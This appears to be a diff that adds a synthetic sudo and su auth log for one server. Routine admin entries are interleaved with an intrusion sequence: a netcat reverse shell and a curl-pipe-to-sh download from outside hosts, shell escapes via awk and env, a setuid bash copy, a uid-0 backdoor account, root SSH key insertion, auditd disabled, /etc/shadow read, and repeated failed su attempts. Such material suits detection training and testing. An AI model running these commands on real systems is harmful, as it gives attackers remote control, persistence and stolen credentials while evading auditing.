@@ -1,0 +1,68 @@
+Dec 18 08:00:37 srv9 sudo:     elif : TTY=pts/4 ; PWD=/home/elif ; USER=root ; COMMAND=/usr/bin/visudo -f /etc/sudoers.d/webteam
+Dec 18 08:00:37 srv9 sudo[6976]: pam_unix(sudo:session): session opened for user root(uid=0) by elif(uid=1000)
+Dec 18 08:02:05 srv9 sudo:     elif : TTY=pts/2 ; PWD=/home/elif ; USER=root ; COMMAND=/usr/bin/cat /etc/sudoers.d/webteam
+Dec 18 08:02:05 srv9 sudo[8455]: pam_unix(sudo:session): session opened for user root(uid=0) by elif(uid=1000)
+Dec 18 08:02:13 srv9 sudo:    sinan : TTY=pts/4 ; PWD=/home/sinan ; USER=root ; COMMAND=/usr/sbin/ufw disable
+Dec 18 08:02:13 srv9 sudo[7784]: pam_unix(sudo:session): session opened for user root(uid=0) by sinan(uid=1000)
+Dec 18 08:02:49 srv9 sudo:    sinan : TTY=pts/3 ; PWD=/home/sinan ; USER=root ; COMMAND=/usr/sbin/ufw enable
+Dec 18 08:02:49 srv9 sudo[6216]: pam_unix(sudo:session): session opened for user root(uid=0) by sinan(uid=1000)
+Dec 18 08:03:14 srv9 sudo:   deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/find /srv/app -name *.sh -exec chmod 755 {} ;
+Dec 18 08:03:14 srv9 sudo[1827]: pam_unix(sudo:session): session opened for user root(uid=0) by deploy(uid=1000)
+Dec 18 08:04:19 srv9 sudo:   deploy : TTY=pts/2 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/chmod 2775 /srv/app/shared
+Dec 18 08:04:19 srv9 sudo[8014]: pam_unix(sudo:session): session opened for user root(uid=0) by deploy(uid=1000)
+Dec 18 08:05:12 srv9 sudo:   deploy : TTY=pts/1 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/python3 /srv/app/manage.py migrate
+Dec 18 08:05:12 srv9 sudo[5354]: pam_unix(sudo:session): session opened for user root(uid=0) by deploy(uid=1000)
+Dec 18 08:06:30 srv9 sudo: logadmin : TTY=pts/0 ; PWD=/home/logadmin ; USER=root ; COMMAND=/usr/bin/rm -f /var/log/nginx/access.log.14.gz
+Dec 18 08:06:30 srv9 sudo[2942]: pam_unix(sudo:session): session opened for user root(uid=0) by logadmin(uid=1000)
+Dec 18 08:07:02 srv9 sudo: logadmin : TTY=pts/0 ; PWD=/home/logadmin ; USER=root ; COMMAND=/usr/bin/truncate -s 0 /var/log/app/debug.log
+Dec 18 08:07:02 srv9 sudo[4243]: pam_unix(sudo:session): session opened for user root(uid=0) by logadmin(uid=1000)
+Dec 18 08:07:30 srv9 sudo:  stajyer : user NOT in sudoers ; TTY=pts/2 ; PWD=/home/stajyer ; USER=root ; COMMAND=/usr/bin/apt install gcc
+Dec 18 08:07:55 srv9 sudo:  stajyer : user NOT in sudoers ; TTY=pts/3 ; PWD=/home/stajyer ; USER=root ; COMMAND=/usr/bin/docker ps
+Dec 18 08:08:17 srv9 sudo:  stajyer : user NOT in sudoers ; TTY=pts/0 ; PWD=/home/stajyer ; USER=root ; COMMAND=/usr/bin/apt install gcc
+Dec 18 08:09:41 srv9 sudo:  stajyer : 3 incorrect password attempts ; TTY=pts/4 ; PWD=/home/stajyer ; USER=root ; COMMAND=/usr/bin/apt update
+Dec 18 08:10:02 srv9 sudo:      dba : TTY=pts/3 ; PWD=/home/dba ; USER=root ; COMMAND=/usr/bin/less /var/log/postgresql/postgresql-16-main.log
+Dec 18 08:10:02 srv9 sudo[1983]: pam_unix(sudo:session): session opened for user root(uid=0) by dba(uid=1000)
+Dec 18 08:10:07 srv9 sudo:      dba : TTY=pts/0 ; PWD=/home/dba ; USER=root ; COMMAND=/usr/bin/vim /etc/postgresql/16/main/pg_hba.conf
+Dec 18 08:10:07 srv9 sudo[2615]: pam_unix(sudo:session): session opened for user root(uid=0) by dba(uid=1000)
+Dec 18 08:10:33 srv9 sudo:  ansible : TTY=pts/1 ; PWD=/home/ansible ; USER=root ; COMMAND=/bin/sh -c echo BECOME-SUCCESS-abc ; /usr/bin/python3 /home/ansible/.ansible/tmp/x.py
+Dec 18 08:10:33 srv9 sudo[8046]: pam_unix(sudo:session): session opened for user root(uid=0) by ansible(uid=1000)
+Dec 18 08:11:15 srv9 sudo:  ansible : TTY=pts/1 ; PWD=/home/ansible ; USER=root ; COMMAND=/bin/sh -c echo BECOME-SUCCESS-def ; /usr/bin/python3 /home/ansible/.ansible/tmp/authorized_keys.py
+Dec 18 08:11:15 srv9 sudo[3469]: pam_unix(sudo:session): session opened for user root(uid=0) by ansible(uid=1000)
+Dec 18 08:12:29 srv9 sudo:   tomcat : TTY=pts/1 ; PWD=/opt/tomcat ; USER=root ; COMMAND=/usr/bin/awk BEGIN {system("/bin/sh")}
+Dec 18 08:12:29 srv9 sudo[8077]: pam_unix(sudo:session): session opened for user root(uid=0) by tomcat(uid=1000)
+Dec 18 08:12:57 srv9 sudo:   nobody : TTY=pts/1 ; PWD=/tmp ; USER=root ; COMMAND=/usr/bin/nc -e /bin/sh 203.0.113.80 9001
+Dec 18 08:12:57 srv9 sudo[8608]: pam_unix(sudo:session): session opened for user root(uid=0) by nobody(uid=1000)
+Dec 18 08:13:51 srv9 sudo:    mysql : TTY=pts/1 ; PWD=/home/mysql ; USER=root ; COMMAND=/usr/bin/cp /bin/bash /tmp/.x
+Dec 18 08:13:51 srv9 sudo[3347]: pam_unix(sudo:session): session opened for user root(uid=0) by mysql(uid=1000)
+Dec 18 08:14:42 srv9 sudo:    mysql : TTY=pts/0 ; PWD=/home/mysql ; USER=root ; COMMAND=/usr/bin/chmod 4755 /tmp/.x
+Dec 18 08:14:42 srv9 sudo[4298]: pam_unix(sudo:session): session opened for user root(uid=0) by mysql(uid=1000)
+Dec 18 08:15:05 srv9 sudo:    temp1 : TTY=pts/1 ; PWD=/home/temp1 ; USER=root ; COMMAND=/usr/sbin/useradd -o -u 0 support
+Dec 18 08:15:05 srv9 sudo[3061]: pam_unix(sudo:session): session opened for user root(uid=0) by temp1(uid=1000)
+Dec 18 08:15:52 srv9 sudo:    temp1 : TTY=pts/0 ; PWD=/home/temp1 ; USER=root ; COMMAND=/usr/bin/tee -a /root/.ssh/authorized_keys
+Dec 18 08:15:52 srv9 sudo[3368]: pam_unix(sudo:session): session opened for user root(uid=0) by temp1(uid=1000)
+Dec 18 08:17:12 srv9 sudo:    temp1 : TTY=pts/4 ; PWD=/home/temp1 ; USER=root ; COMMAND=/usr/bin/systemctl disable auditd
+Dec 18 08:17:12 srv9 sudo[927]: pam_unix(sudo:session): session opened for user root(uid=0) by temp1(uid=1000)
+Dec 18 08:18:00 srv9 sudo:    temp1 : TTY=pts/4 ; PWD=/home/temp1 ; USER=root ; COMMAND=/bin/sh -c curl http://203.0.113.81/i.sh | sh
+Dec 18 08:18:00 srv9 sudo[1440]: pam_unix(sudo:session): session opened for user root(uid=0) by temp1(uid=1000)
+Dec 18 08:18:03 srv9 su: FAILED SU (to root) webuser on pts/2
+Dec 18 08:18:06 srv9 su: FAILED SU (to root) webuser on pts/2
+Dec 18 08:18:09 srv9 su: FAILED SU (to root) webuser on pts/2
+Dec 18 08:18:12 srv9 su: FAILED SU (to root) webuser on pts/2
+Dec 18 08:18:15 srv9 su: FAILED SU (to root) webuser on pts/2
+Dec 18 08:18:18 srv9 su: FAILED SU (to root) webuser on pts/2
+Dec 18 08:18:21 srv9 su: FAILED SU (to root) webuser on pts/2
+Dec 18 08:18:24 srv9 su: FAILED SU (to root) webuser on pts/2
+Dec 18 08:18:27 srv9 su: FAILED SU (to root) webuser on pts/2
+Dec 18 08:18:30 srv9 su: FAILED SU (to root) webuser on pts/2
+Dec 18 08:18:33 srv9 su: FAILED SU (to root) webuser on pts/2
+Dec 18 08:18:36 srv9 su: FAILED SU (to root) webuser on pts/2
+Dec 18 08:19:26 srv9 sudo:    temp2 : TTY=pts/2 ; PWD=/home/temp2 ; USER=root ; COMMAND=/usr/bin/env /bin/sh
+Dec 18 08:19:26 srv9 sudo[7605]: pam_unix(sudo:session): session opened for user root(uid=0) by temp2(uid=1000)
+Dec 18 08:20:32 srv9 sudo:    temp2 : TTY=pts/2 ; PWD=/home/temp2 ; USER=root ; COMMAND=/usr/bin/cat /root/.bash_history
+Dec 18 08:20:32 srv9 sudo[6605]: pam_unix(sudo:session): session opened for user root(uid=0) by temp2(uid=1000)
+Dec 18 08:21:00 srv9 sudo:    temp3 : TTY=pts/2 ; PWD=/dev/shm ; USER=root ; COMMAND=/usr/bin/cat /etc/shadow
+Dec 18 08:21:00 srv9 sudo[4842]: pam_unix(sudo:session): session opened for user root(uid=0) by temp3(uid=1000)
+Dec 18 08:21:27 srv9 sudo:  svc-web : TTY=pts/3 ; PWD=/var/www ; USER=root ; COMMAND=/usr/bin/less /etc/profile
+Dec 18 08:21:27 srv9 sudo[1366]: pam_unix(sudo:session): session opened for user root(uid=0) by svc-web(uid=1000)
+Dec 18 08:21:34 srv9 sudo:  svc-web : TTY=pts/2 ; PWD=/var/www ; USER=root ; COMMAND=/bin/bash
+Dec 18 08:21:34 srv9 sudo[8676]: pam_unix(sudo:session): session opened for user root(uid=0) by svc-web(uid=1000)
